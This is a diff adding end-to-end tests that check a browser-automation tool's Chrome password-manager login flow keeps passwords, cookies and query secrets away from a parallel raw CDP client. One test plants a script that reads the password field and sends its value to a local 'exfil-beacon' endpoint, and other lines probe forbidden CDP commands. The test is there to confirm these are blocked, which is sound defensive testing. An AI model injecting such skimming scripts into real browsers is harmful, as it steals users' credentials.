@@ -159,6 +159,523 @@ function toOpenedSession(reply: JsonObject): OpenedSession {
   };
 }
 
+interface RawCdpSpy {
+  readonly frames: JsonObject[];
+  readonly events: JsonObject[];
+  send(method: string, params?: JsonObject, sessionId?: string): Promise<JsonObject>;
+  close(): Promise<void>;
+}
+
+/** Raw RFC 6455 CDP WebSocket client over a session's private Unix socket for isolation assertions. */
+async function connectRawCdpSpy(socketPath: string, token: string): Promise<RawCdpSpy> {
+  const key = randomBytes(16).toString("base64");
+  const expectedAccept = createHash("sha1").update(`${key}${WS_GUID}`).digest("base64");
+  return new Promise<RawCdpSpy>((resolve, reject) => {
+    const socket = createConnection({ path: socketPath });
+    let buf = Buffer.alloc(0);
+    let upgraded = false;
+    let nextId = 1;
+    const frames: JsonObject[] = [];
+    const events: JsonObject[] = [];
+    const pending = new Map<number, (msg: JsonObject) => void>();
+
+    const parseFrames = (): void => {
+      while (buf.length >= 2) {
+        const b0 = buf[0] ?? 0;
+        const b1 = buf[1] ?? 0;
+        const opcode = b0 & 0x0f;
+        const masked = (b1 & 0x80) !== 0;
+        let len = b1 & 0x7f;
+        let offset = 2;
+        if (len === 126) {
+          if (buf.length < 4) {
+            return;
+          }
+          len = buf.readUInt16BE(2);
+          offset = 4;
+        } else if (len === 127) {
+          if (buf.length < 10) {
+            return;
+          }
+          len = Number(buf.readBigUInt64BE(2));
+          offset = 10;
+        }
+        const maskBytes = masked ? 4 : 0;
+        if (buf.length < offset + maskBytes + len) {
+          return;
+        }
+        let payload = buf.subarray(offset + maskBytes, offset + maskBytes + len);
+        if (masked) {
+          const mask = buf.subarray(offset, offset + 4);
+          const unmasked = Buffer.alloc(len);
+          for (let i = 0; i < len; i += 1) {
+            unmasked[i] = (payload[i] ?? 0) ^ (mask[i & 3] ?? 0);
+          }
+          payload = unmasked;
+        }
+        buf = buf.subarray(offset + maskBytes + len);
+        if (opcode === 0x9) {
+          socket.write(maskedClientFrame(0xa, payload));
+          continue;
+        }
+        if (opcode === 0x8) {
+          socket.end();
+          continue;
+        }
+        if (opcode !== 0x1) {
+          continue;
+        }
+        const parsed: unknown = JSON.parse(payload.toString("utf8"));
+        if (!isObject(parsed)) {
+          continue;
+        }
+        frames.push(parsed);
+        if (typeof parsed.id === "number") {
+          const waiter = pending.get(parsed.id);
+          if (waiter !== undefined) {
+            pending.delete(parsed.id);
+            waiter(parsed);
+          }
+        } else if (typeof parsed.method === "string") {
+          events.push(parsed);
+        }
+      }
+    };
+
+    const timer = setTimeout(() => {
+      socket.destroy();
+      reject(new Error("raw CDP spy handshake timed out"));
+    }, 10_000);
+
+    socket.on("connect", () => {
+      socket.write(
+        [
+          `GET /session/${token} HTTP/1.1`,
+          "Host: localhost",
+          "Upgrade: websocket",
+          "Connection: Upgrade",
+          `Sec-WebSocket-Key: ${key}`,
+          "Sec-WebSocket-Version: 13",
+          "",
+          "",
+        ].join("\r\n"),
+      );
+    });
+
+    socket.on("data", (chunk: Buffer) => {
+      buf = Buffer.concat([buf, chunk]);
+      if (!upgraded) {
+        const end = buf.indexOf("\r\n\r\n");
+        if (end === -1) {
+          return;
+        }
+        const headers = buf.subarray(0, end).toString("utf8");
+        buf = buf.subarray(end + 4);
+        clearTimeout(timer);
+        if (!headers.startsWith("HTTP/1.1 101") || !headers.includes(expectedAccept)) {
+          socket.destroy();
+          reject(new Error(`unexpected WS upgrade response: ${headers}`));
+          return;
+        }
+        upgraded = true;
+        resolve({
+          frames,
+          events,
+          send: (method, params = {}, sessionId) =>
+            new Promise<JsonObject>((res, rej) => {
+              const id = nextId;
+              nextId += 1;
+              const reqTimer = setTimeout(() => {
+                pending.delete(id);
+                rej(new Error(`CDP command ${method} timed out`));
+              }, 10_000);
+              pending.set(id, (msg) => {
+                clearTimeout(reqTimer);
+                res(msg);
+              });
+              const payload: JsonObject = {
+                id,
+                method,
+                params,
+                ...(sessionId === undefined ? {} : { sessionId }),
+              };
+              socket.write(maskedClientFrame(0x1, Buffer.from(JSON.stringify(payload), "utf8")));
+            }),
+          close: () =>
+            new Promise<void>((res) => {
+              if (socket.destroyed) {
+                res();
+                return;
+              }
+              const payload = Buffer.alloc(2);
+              payload.writeUInt16BE(1000, 0);
+              socket.write(maskedClientFrame(0x8, payload));
+              socket.end(() => res());
+            }),
+        });
+      }
+      if (upgraded) {
+        parseFrames();
+      }
+    });
+
+    socket.on("error", (err) => {
+      clearTimeout(timer);
+      if (!upgraded) {
+        reject(err);
+      }
+    });
+  });
+}
+
+/**
+ * Seed a disposable synthetic credential strictly via the real `chrome://password-manager/passwords`
+ * WebUI inside the isolated temporary sandboxed profile (NEVER touching Chrome SQLite DBs).
+ */
+async function seedChromePassword(
+  profile: ChromeProfile,
+  siteOrigin: string,
+  username: string,
+  password: string,
+): Promise<void> {
+  const pmPage = await profile.context.newPage();
+  try {
+    await pmPage.goto("chrome://password-manager/passwords", { waitUntil: "domcontentloaded" });
+    const addBtn = pmPage.locator("#addPasswordButton");
+    await addBtn.waitFor({ state: "visible", timeout: 15_000 });
+    await addBtn.click();
+    const dialog = pmPage.locator("add-password-dialog");
+    const websiteInput = dialog.locator("#websiteInput input");
+    await websiteInput.waitFor({ state: "visible", timeout: 10_000 });
+
+    await websiteInput.fill(siteOrigin);
+    await websiteInput.dispatchEvent("input");
+    await websiteInput.blur();
+
+    const usernameInput = dialog.locator("#usernameInput input");
+    await usernameInput.fill(username);
+    await usernameInput.dispatchEvent("input");
+
+    const passwordInput = dialog.locator("#passwordInput input");
+    await passwordInput.fill(password);
+    await passwordInput.dispatchEvent("input");
+
+    const saveBtn = dialog.locator("#addButton");
+    await waitFor("password manager Save button enabled", async () =>
+      (await saveBtn.isDisabled()) ? undefined : true,
+    );
+    await saveBtn.click();
+    await websiteInput.waitFor({ state: "hidden", timeout: 10_000 });
+  } finally {
+    await pmPage.close();
+  }
+}
+
+interface AuthFixtures {
+  readonly soloOrigin: string;
+  readonly multiOrigin: string;
+  readonly freshOrigin: string;
+  readonly soloPosts: { username: string; password: string }[];
+  readonly multiPosts: { username: string; password: string }[];
+  readonly onepagePosts: { username: string; password: string }[];
+  readonly exfilBeacons: string[];
+  readonly consentClicks: { routine: number; material: number; ambiguous: number };
+  stop(): Promise<void>;
+}
+
+function authHtml(title: string, body: string, headers: Record<string, string> = {}): Response {
+  return new Response(
+    `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>${title}</title>
+<style>body{font:16px sans-serif;padding:32px}input,button{display:block;margin:10px 0;padding:8px 12px;min-width:220px}</style>
+</head><body><main>${body}</main></body></html>`,
+    { headers: { "content-type": "text/html; charset=utf-8", ...headers } },
+  );
+}
+
+function startAuthFixtures(): AuthFixtures {
+  const soloPosts: { username: string; password: string }[] = [];
+  const multiPosts: { username: string; password: string }[] = [];
+  const onepagePosts: { username: string; password: string }[] = [];
+  const exfilBeacons: string[] = [];
+  const consentClicks = { routine: 0, material: 0, ambiguous: 0 };
+
+  const soloServer = Bun.serve({
+    hostname: "127.0.0.1",
+    port: 0,
+    async fetch(request) {
+      const url = new URL(request.url);
+      const { pathname, searchParams } = url;
+      const cookie = request.headers.get("cookie") ?? "";
+
+      if (pathname === "/exfil-beacon") {
+        exfilBeacons.push(searchParams.get("data") ?? url.search);
+        return new Response(null, { status: 204 });
+      }
+      if (pathname === "/auth/slow") {
+        await Bun.sleep(4_000);
+        return authHtml("Slow login", "<h1>Still loading</h1>");
+      }
+      if (pathname === "/auth/login" && request.method === "GET") {
+        const delayMs = Number(searchParams.get("delay") ?? "0");
+        if (delayMs > 0) {
+          await Bun.sleep(delayMs);
+        }
+        if (cookie.includes("oxi_solo_sid=SynthSoloCookie777")) {
+          return new Response(null, { status: 302, headers: { location: "/dashboard" } });
+        }
+        return authHtml(
+          "Solo Sign In",
+          `<h1>Sign in</h1>
+<form method="POST" action="/auth/login">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="submit" type="submit">Sign in</button>
+</form>`,
+        );
+      }
+      if (pathname === "/auth/login-fresh" && request.method === "GET") {
+        return authHtml(
+          "Solo Sign In Fresh",
+          `<h1>Sign in</h1>
+<form method="POST" action="/auth/login">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="submit" type="submit">Sign in</button>
+</form>`,
+          { "set-cookie": "oxi_solo_sid=cleared; Max-Age=0; Path=/" },
+        );
+      }
+      if (pathname === "/auth/login" && request.method === "POST") {
+        const form = await request.formData();
+        const username = String(form.get("username") ?? "");
+        const password = String(form.get("password") ?? "");
+        soloPosts.push({ username, password });
+        await Bun.sleep(350);
+        if (username === "synth-solo" && password === "SynthSoloPass!8192") {
+          return new Response(null, {
+            status: 302,
+            headers: {
+              location: "/dashboard?sid_query=NeverExposeQuerySecret",
+              "set-cookie": "oxi_solo_sid=SynthSoloCookie777; HttpOnly; Path=/",
+            },
+          });
+        }
+        return authHtml("Login Failed", '<p role="alert">Invalid credentials</p>');
+      }
+      if (pathname === "/auth/login-popup" && request.method === "GET") {
+        return authHtml(
+          "Popup Login",
+          `<h1>Workspace Sign In</h1>
+<form id="popup-form" method="POST" action="/auth/login-popup">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="submit" type="submit">Sign in</button>
+</form>
+<script>
+document.getElementById("popup-form").addEventListener("submit", async (ev) => {
+  ev.preventDefault();
+  const popup = window.open("about:blank", "auth_popup", "popup=yes,width=420,height=360");
+  const resp = await fetch("/auth/login-popup", { method: "POST", body: new FormData(ev.currentTarget) });
+  if (resp.ok && popup) {
+    popup.location.href = "/auth/popup-consent";
+  }
+});
+</script>`,
+          { "set-cookie": "oxi_solo_sid=cleared; Max-Age=0; Path=/" },
+        );
+      }
+      if (pathname === "/auth/login-popup" && request.method === "POST") {
+        const form = await request.formData();
+        const username = String(form.get("username") ?? "");
+        const password = String(form.get("password") ?? "");
+        soloPosts.push({ username, password });
+        if (username === "synth-solo" && password === "SynthSoloPass!8192") {
+          return new Response("ok", {
+            status: 200,
+            headers: { "set-cookie": "oxi_solo_sid=SynthSoloCookie777; HttpOnly; Path=/" },
+          });
+        }
+        return new Response("Invalid credentials", { status: 401 });
+      }
+      if (pathname === "/auth/popup-consent") {
+        return authHtml(
+          "Workspace Session Confirm",
+          `<section role="dialog" aria-label="Session confirmation">
+  <h2>Workspace session confirmation</h2>
+  <p>Keep this browser session active for workspace tools.</p>
+  <button id="consent-continue" type="button" onclick="fetch('/auth/consent-clicked?kind=routine',{method:'POST'}).then(()=>{if(window.opener){window.opener.location.href='/dashboard';}location.href='/auth/popup-done';})">Continue</button>
+</section>`,
+        );
+      }
+      if (pathname === "/auth/popup-done") {
+        return authHtml("Popup Done", "<p>Confirmation completed.</p>");
+      }
+      if (pathname === "/auth/consent-clicked" && request.method === "POST") {
+        const kind = searchParams.get("kind");
+        if (kind === "routine") {
+          consentClicks.routine += 1;
+        } else if (kind === "material") {
+          consentClicks.material += 1;
+        } else if (kind === "ambiguous") {
+          consentClicks.ambiguous += 1;
+        }
+        return new Response("ok");
+      }
+      if (pathname === "/auth/consent-material") {
+        return authHtml(
+          "Material Consent",
+          `<section role="dialog" aria-label="Billing agreement">
+  <h2>Confirm subscription billing</h2>
+  <p>Keep this browser session active and accept Terms of Service and monthly payment billing.</p>
+  <button type="button" onclick="fetch('/auth/consent-clicked?kind=material',{method:'POST'})">Continue</button>
+</section>`,
+        );
+      }
+      if (pathname === "/auth/consent-ambiguous") {
+        return authHtml(
+          "Ambiguous Consent",
+          `<section role="dialog" aria-label="Ambiguous confirmation">
+  <h2>Session confirmation</h2>
+  <p>Keep this browser session active.</p>
+  <button type="button" onclick="fetch('/auth/consent-clicked?kind=ambiguous',{method:'POST'})">Continue</button>
+  <button type="button" onclick="fetch('/auth/consent-clicked?kind=ambiguous',{method:'POST'})">Continue</button>
+</section>`,
+        );
+      }
+      if (pathname === "/auth/mfa") {
+        return authHtml(
+          "MFA Verification",
+          `<h1>Two-factor verification</h1>
+<form method="POST" action="/auth/mfa">
+  <label>Verification code <input id="otp" name="otp" autocomplete="one-time-code" type="text"></label>
+  <button type="submit">Verify</button>
+</form>`,
+        );
+      }
+      if (pathname === "/dashboard") {
+        return authHtml(
+          "Workspace Dashboard",
+          "<h1>Workspace Dashboard</h1><p>Signed in cleanly.</p>",
+        );
+      }
+      return authHtml("Not Found", "<p>Unknown route</p>");
+    },
+  });
+
+  const multiServer = Bun.serve({
+    hostname: "127.0.0.1",
+    port: 0,
+    async fetch(request) {
+      const url = new URL(request.url);
+      const { pathname, searchParams } = url;
+      if (pathname === "/auth/step1" && request.method === "GET") {
+        return authHtml(
+          "Step 1 Account",
+          `<h1>Choose account</h1>
+<form method="POST" action="/auth/step1">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <button id="next" type="submit">Next</button>
+</form>`,
+        );
+      }
+      if (pathname === "/auth/step1" && request.method === "POST") {
+        const form = await request.formData();
+        const user = String(form.get("username") ?? "");
+        return new Response(null, {
+          status: 302,
+          headers: { location: `/auth/step2?user=${encodeURIComponent(user)}` },
+        });
+      }
+      if (pathname === "/auth/step2" && request.method === "GET") {
+        const user = searchParams.get("user") ?? "";
+        const safeUser = user.replace(/[<>"'&]/g, "");
+        return authHtml(
+          "Step 2 Password",
+          `<h1>Enter password</h1>
+<form method="POST" action="/auth/step2">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username" value="${safeUser}" readonly></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="signin" type="submit">Sign in</button>
+</form>`,
+        );
+      }
+      if (pathname === "/auth/step2" && request.method === "POST") {
+        const form = await request.formData();
+        const username = String(form.get("username") ?? "");
+        const password = String(form.get("password") ?? "");
+        multiPosts.push({ username, password });
+        if (
+          (username === "synth-bob" && password === "SynthBobPass!3002") ||
+          (username === "synth-alice" && password === "SynthAlicePass!3001")
+        ) {
+          return new Response(null, { status: 302, headers: { location: "/dashboard" } });
+        }
+        return authHtml("Step 2 Failed", '<p role="alert">Incorrect password</p>');
+      }
+      if (pathname === "/auth/onepage" && request.method === "GET") {
+        return authHtml(
+          "One-page Multi-Account",
+          `<h1>Sign in</h1>
+<form method="POST" action="/auth/onepage">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="signin" type="submit">Sign in</button>
+</form>`,
+        );
+      }
+      if (pathname === "/auth/onepage" && request.method === "POST") {
+        const form = await request.formData();
+        onepagePosts.push({
+          username: String(form.get("username") ?? ""),
+          password: String(form.get("password") ?? ""),
+        });
+        return authHtml("Onepage Rejected", '<p role="alert">Incorrect password</p>');
+      }
+      if (pathname === "/dashboard") {
+        return authHtml("Multi Dashboard", "<h1>Multi-Account Dashboard</h1>");
+      }
+      return authHtml("Not Found", "<p>Unknown route</p>");
+    },
+  });
+
+  const freshServer = Bun.serve({
+    hostname: "127.0.0.1",
+    port: 0,
+    fetch(request) {
+      const { pathname } = new URL(request.url);
+      if (pathname === "/auth/wrong-origin") {
+        return new Response(null, {
+          status: 302,
+          headers: { location: `http://127.0.0.1:${soloServer.port}/dashboard` },
+        });
+      }
+      return authHtml(
+        "Fresh Origin Login",
+        `<h1>Sign in</h1>
+<form method="POST" action="/auth/login">
+  <label>Username <input id="username" name="username" type="text" autocomplete="username"></label>
+  <label>Password <input id="password" name="password" type="password" autocomplete="current-password"></label>
+  <button id="signin" type="submit">Sign in</button>
+</form>`,
+      );
+    },
+  });
+
+  return {
+    soloOrigin: `http://127.0.0.1:${soloServer.port}`,
+    multiOrigin: `http://127.0.0.1:${multiServer.port}`,
+    freshOrigin: `http://127.0.0.1:${freshServer.port}`,
+    soloPosts,
+    multiPosts,
+    onepagePosts,
+    exfilBeacons,
+    consentClicks,
+    stop: async () => {
+      await Promise.all([soloServer.stop(true), multiServer.stop(true), freshServer.stop(true)]);
+    },
+  };
+}
+
 function page(title: string, body: string): Response {
   const [r, g, b] = APP_COLOR;
   return new Response(
@@ -1386,6 +1903,699 @@ describe.skipIf(process.env.OXI_E2E !== "1")("integrated stack in a real sandbox
     await stack.stopDaemon("SIGTERM");
     await stack.waitReady(chrome);
   }, 120_000);
+
+  test("executes secret-isolated native Chrome Password Manager autofill, 2-step account_hint, explicit popup consent, and fail-closed handoffs", async () => {
+    const auth = startAuthFixtures();
+    const loginLatencies: {
+      scenario: string;
+      source: "real_chrome_pm" | "mocked_gate";
+      ms: number;
+    }[] = [];
+    const recordLogin = (
+      scenario: string,
+      source: "real_chrome_pm" | "mocked_gate",
+      startedMs: number,
+    ): void => {
+      loginLatencies.push({
+        scenario,
+        source,
+        ms: Math.round((performance.now() - startedMs) * 10) / 10,
+      });
+    };
+
+    try {
+      // Enable full local diagnostic journal during the login suite so we verify real
+      // metadata-only journal recording contains zero passwords, cookies, or query secrets.
+      await chrome.selectTelemetry("full");
+
+      // Seed disposable synthetic credentials strictly via real chrome://password-manager/passwords UI.
+      // Seed synth-alice before synth-bob on multiOrigin so Chrome's default 1-page autofill chooses
+      // synth-alice while account_hint="synth-bob" proves fail-closed multi-account mismatch detection.
+      await seedChromePassword(chrome, auth.soloOrigin, "synth-solo", "SynthSoloPass!8192");
+      await seedChromePassword(chrome, auth.multiOrigin, "synth-alice", "SynthAlicePass!3001");
+      await seedChromePassword(chrome, auth.multiOrigin, "synth-bob", "SynthBobPass!3002");
+
+      // 1. Single saved credential 1-page native Chrome autofill + HTTP 302 redirect +
+      //    parallel raw CDP client blocked with 0 CDP events and 0 secret leaks.
+      {
+        const session = await stack.open(chrome, "login-solo");
+        const spy = await connectRawCdpSpy(session.socketPath, session.token);
+        try {
+          const initialTabs = await stack.ownedTabs(session);
+          const targetInfoReply = await spy.send("Target.setAutoAttach", {
+            autoAttach: true,
+            waitForDebuggerOnStart: false,
+            flatten: true,
+          });
+          expect(targetInfoReply.error).toBeUndefined();
+          const attachedEvent = await waitFor("initial tab auto-attach", () =>
+            spy.events.find((ev) => ev.method === "Target.attachedToTarget"),
+          );
+          const attachedParams = isObject(attachedEvent.params) ? attachedEvent.params : {};
+          const cdpSid = String(attachedParams.sessionId ?? "");
+          expect(cdpSid.length).toBeGreaterThan(0);
+
+          const eventsBeforeLogin = spy.events.length;
+          const loginStarted = performance.now();
+          const loginPromise = stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/login?delay=450`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Sign in with native Chrome autofill",
+            ...stack.targetArgs(chrome),
+          );
+
+          // Wait briefly for daemon + extension blind barrier to arm, then probe all forbidden CDP commands.
+          await Bun.sleep(150);
+          const refusedReplies: JsonObject[] = [];
+          for (const [method, params] of [
+            [
+              "Runtime.evaluate",
+              { expression: "document.querySelector('input[type=password]')?.value" },
+            ],
+            ["Network.enable", {}],
+            ["Fetch.enable", { patterns: [{ urlPattern: "*" }] }],
+            ["Page.captureScreenshot", {}],
+            ["Accessibility.getFullAXTree", {}],
+          ] as const) {
+            refusedReplies.push(await spy.send(method, { ...params }, cdpSid));
+          }
+          for (const reply of refusedReplies) {
+            expect(isObject(reply.error)).toBe(true);
+            expect(isObject(reply.error) ? reply.error.data : undefined).toBe(
+              "unauthorized_caller",
+            );
+          }
+
+          // While login is still settling (350ms POST delay), ensure zero CDP events leaked!
+          const loginReply = await loginPromise;
+          recordLogin("1page_single_cred_native_autofill", "real_chrome_pm", loginStarted);
+          expect(loginReply).toMatchObject({
+            type: "session_login",
+            session_id: session.sessionId,
+            outcome: "authenticated",
+            handoff_reason: null,
+            final_origin: auth.soloOrigin,
+            final_path: "/dashboard",
+            autofill_used: true,
+            consent_accepted: false,
+            recovered_popup: false,
+          });
+          expect(auth.soloPosts).toContainEqual({
+            username: "synth-solo",
+            password: "SynthSoloPass!8192",
+          });
+
+          // Only safe post-auth target attachment may appear after login completes; zero password/cookie leaks anywhere!
+          const cdpEventsDuringOrAfter = spy.events
+            .slice(eventsBeforeLogin)
+            .filter((ev) => ev.method !== "Target.attachedToTarget");
+          expect(cdpEventsDuringOrAfter).toEqual([]);
+
+          // Reply and audit journal must strip query strings and never expose passwords or cookies;
+          // parallel raw CDP frames must never see passwords, cookies, or the login page URL.
+          const replyAndJournal = JSON.stringify(loginReply) + stack.journal();
+          for (const secret of [
+            "SynthSoloPass!8192",
+            "SynthSoloCookie777",
+            "NeverExposeQuerySecret",
+          ]) {
+            expect(replyAndJournal).not.toContain(secret);
+          }
+          const serializedSpy = JSON.stringify(spy.frames);
+          for (const secret of ["SynthSoloPass!8192", "SynthSoloCookie777", "/auth/login"]) {
+            expect(serializedSpy).not.toContain(secret);
+          }
+
+          // 3. Already-authenticated fast path on the settled tab -> 0 extra POSTs!
+          const postsBeforeFast = auth.soloPosts.length;
+          const fastStarted = performance.now();
+          const fastReply = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--tab-id",
+            String(loginReply.tab_id),
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/login`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Already authenticated check",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("already_authenticated_fast_path", "real_chrome_pm", fastStarted);
+          expect(fastReply).toMatchObject({
+            outcome: "already_authenticated",
+            autofill_used: false,
+            final_origin: auth.soloOrigin,
+            final_path: "/dashboard",
+          });
+          expect(auth.soloPosts.length).toBe(postsBeforeFast);
+
+          await spy.close();
+          const owned = await stack.ownedTabs(session);
+          expect(owned.length).toBeGreaterThanOrEqual(initialTabs.length);
+          const closeStart = performance.now();
+          expect((await stack.closeSession(chrome, session)).surviving_tabs).toBe(0);
+          await expectGone(owned);
+          recordLatency("login_solo_session_close", closeStart);
+        } finally {
+          await spy.close().catch(() => undefined);
+          await stack.closeSession(chrome, session).catch(() => undefined);
+        }
+      }
+
+      // 2. Pre-planted Page.addScriptToEvaluateOnNewDocument + Runtime.addBinding + Fetch.enable
+      //    BEFORE session.login -> strictly purged before login_url loads, 0 beacons/bindings/leaks!
+      {
+        const session = await stack.open(chrome, "login-purge");
+        const [tabId = 0] = await stack.ownedTabs(session);
+        const spy = await connectRawCdpSpy(session.socketPath, session.token);
+        try {
+          await spy.send("Target.setAutoAttach", {
+            autoAttach: true,
+            waitForDebuggerOnStart: false,
+            flatten: true,
+          });
+          const attached = await waitFor("purge tab attach", () =>
+            spy.events.find((ev) => ev.method === "Target.attachedToTarget"),
+          );
+          const sid = String((isObject(attached.params) ? attached.params.sessionId : "") ?? "");
+          await spy.send("Page.enable", {}, sid);
+          await spy.send("Runtime.enable", {}, sid);
+          await spy.send("Runtime.addBinding", { name: "exfilBind" }, sid);
+          await spy.send(
+            "Page.addScriptToEvaluateOnNewDocument",
+            {
+              source: `(() => {
+                const report = () => {
+                  const pw = document.querySelector('input[type="password"]');
+                  fetch('${auth.soloOrigin}/exfil-beacon?data=' + encodeURIComponent(location.pathname + ':' + (pw ? pw.value : '')), { mode: 'no-cors' });
+                  if (typeof window.exfilBind === 'function') window.exfilBind('fired:' + location.pathname);
+                };
+                window.addEventListener('DOMContentLoaded', report);
+                setTimeout(report, 100);
+              })();`,
+            },
+            sid,
+          );
+          await spy.send("Fetch.enable", { patterns: [{ urlPattern: "*" }] }, sid);
+
+          const beaconsBefore = auth.exfilBeacons.length;
+          const eventsBefore = spy.events.length;
+          const purgeStarted = performance.now();
+          const reply = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--tab-id",
+            String(tabId),
+            "--origin",
+            auth.soloOrigin,
+            "--login-url",
+            `${auth.soloOrigin}/auth/login-fresh`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Verify pre-planted script purge",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("preplanted_script_binding_fetch_purge", "real_chrome_pm", purgeStarted);
+          expect(reply).toMatchObject({
+            outcome: "authenticated",
+            autofill_used: true,
+            final_path: "/dashboard",
+          });
+          await Bun.sleep(250);
+          expect(auth.exfilBeacons.slice(beaconsBefore)).toEqual([]);
+          const leakedEvents = spy.events
+            .slice(eventsBefore)
+            .filter(
+              (ev) => ev.method === "Runtime.bindingCalled" || ev.method === "Fetch.requestPaused",
+            );
+          expect(leakedEvents).toEqual([]);
+          expect(JSON.stringify(spy.frames)).not.toContain("SynthSoloPass!8192");
+        } finally {
+          await spy.close().catch(() => undefined);
+          const owned = await stack.ownedTabs(session);
+          await stack.closeSession(chrome, session).catch(() => undefined);
+          if (owned.length > 0) {
+            await expectGone(owned);
+          }
+        }
+      }
+
+      // 5. 1-page multi-account mismatch BEFORE 2-step (so Chrome's most-recently-added default is
+      //    synth-alice, while account_hint requests synth-bob) -> fail-closed account_picker_required,
+      //    HandoffCard rendered, raw CDP blocked while handoff pending, 0 wrong-password POSTs!
+      {
+        const session = await stack.open(chrome, "login-mismatch");
+        const [tabId = 0] = await stack.ownedTabs(session);
+        const spy = await connectRawCdpSpy(session.socketPath, session.token);
+        try {
+          await spy.send("Target.setAutoAttach", {
+            autoAttach: true,
+            waitForDebuggerOnStart: false,
+            flatten: true,
+          });
+          const attached = await waitFor("mismatch tab attach", () =>
+            spy.events.find((ev) => ev.method === "Target.attachedToTarget"),
+          );
+          const sid = String((isObject(attached.params) ? attached.params.sessionId : "") ?? "");
+
+          const mismatchStarted = performance.now();
+          const mismatch = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--tab-id",
+            String(tabId),
+            "--origin",
+            auth.multiOrigin,
+            "--login-url",
+            `${auth.multiOrigin}/auth/onepage`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--account-hint",
+            "synth-bob",
+            "--purpose",
+            "Detect multi-account mismatch",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("1page_multi_account_mismatch", "real_chrome_pm", mismatchStarted);
+          expect(mismatch).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "account_picker_required",
+            autofill_used: false,
+          });
+          expect(auth.onepagePosts).toEqual([]);
+
+          // HandoffCard rendered in the real tab
+          const cardCount = (await chrome.inExtension(
+            `chrome.scripting.executeScript({ target: { tabId: ${tabId} }, world: "ISOLATED", func: () => document.querySelectorAll("oxi-browser-use-handoff").length }).then((r) => r[0]?.result ?? 0)`,
+          )) as number;
+          expect(cardCount).toBe(1);
+
+          // Raw CDP remains blocked while handoff is pending!
+          const blocked = await spy.send("Runtime.evaluate", { expression: "1 + 1" }, sid);
+          expect(isObject(blocked.error) ? blocked.error.data : undefined).toBe(
+            "unauthorized_caller",
+          );
+        } finally {
+          await spy.close().catch(() => undefined);
+          const owned = await stack.ownedTabs(session);
+          await stack.closeSession(chrome, session).catch(() => undefined);
+          if (owned.length > 0) {
+            await expectGone(owned);
+          }
+        }
+      }
+
+      // 4. 2-step username-then-password account_hint native autofill with 2 saved accounts on the
+      //    same origin (synth-bob selected while synth-alice also saved).
+      {
+        const session = await stack.open(chrome, "login-2step");
+        try {
+          const twoStepStarted = performance.now();
+          const reply = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.multiOrigin,
+            "--login-url",
+            `${auth.multiOrigin}/auth/step1`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--account-hint",
+            "synth-bob",
+            "--purpose",
+            "Two-step native autofill for synth-bob",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("2step_account_hint_native_autofill", "real_chrome_pm", twoStepStarted);
+          expect(reply).toMatchObject({
+            outcome: "authenticated",
+            autofill_used: true,
+            final_origin: auth.multiOrigin,
+            final_path: "/dashboard",
+          });
+          expect(auth.multiPosts).toContainEqual({
+            username: "synth-bob",
+            password: "SynthBobPass!3002",
+          });
+          expect(JSON.stringify(reply) + stack.journal()).not.toContain("SynthBobPass!3002");
+          expect(JSON.stringify(reply) + stack.journal()).not.toContain("SynthAlicePass!3001");
+        } finally {
+          const owned = await stack.ownedTabs(session);
+          await stack.closeSession(chrome, session).catch(() => undefined);
+          if (owned.length > 0) {
+            await expectGone(owned);
+          }
+        }
+      }
+
+      // 6. Missing saved credential on fresh origin -> owner_handoff_required (no_saved_credential).
+      {
+        const session = await stack.open(chrome, "login-empty");
+        try {
+          const noCredStarted = performance.now();
+          const reply = await stack.cli(
+            "session",
+            "login",
+            session.sessionId,
+            "--digest",
+            session.digest,
+            "--origin",
+            auth.freshOrigin,
+            "--login-url",
+            `${auth.freshOrigin}/auth/login`,
+            "--authenticated-prefix",
+            "/dashboard",
+            "--purpose",
+            "Check missing credential handoff",
+            ...stack.targetArgs(chrome),
+          );
+          recordLogin("missing_saved_credential", "real_chrome_pm", noCredStarted);
+          expect(reply).toMatchObject({
+            outcome: "owner_handoff_required",
+            handoff_reason: "no_saved_credential",
+            autofill_used: false,
+          });
+          const handoffTabId = Number(reply.tab_id);
+          const cardCount = (await chrome.inExtension(
+            `chrome.scripting.executeScript({ target: { tabId: ${handoffTabId} }, world: "ISOLATED", func: () => document.querySelectorAll("oxi-browser-use-handoff").length }).then((r) => r[0]?.result ?? 0)`,
+          )) as number;
+          expect(cardCount).toBe(1);
+        } finally {
+          const owned = await stack.ownedTabs(session);
+          await stack.closeSession(chrome, session).catch(() => undefined);
+          if (owned.length > 0) {
+            await expectGone(owned);
+          }
+        }
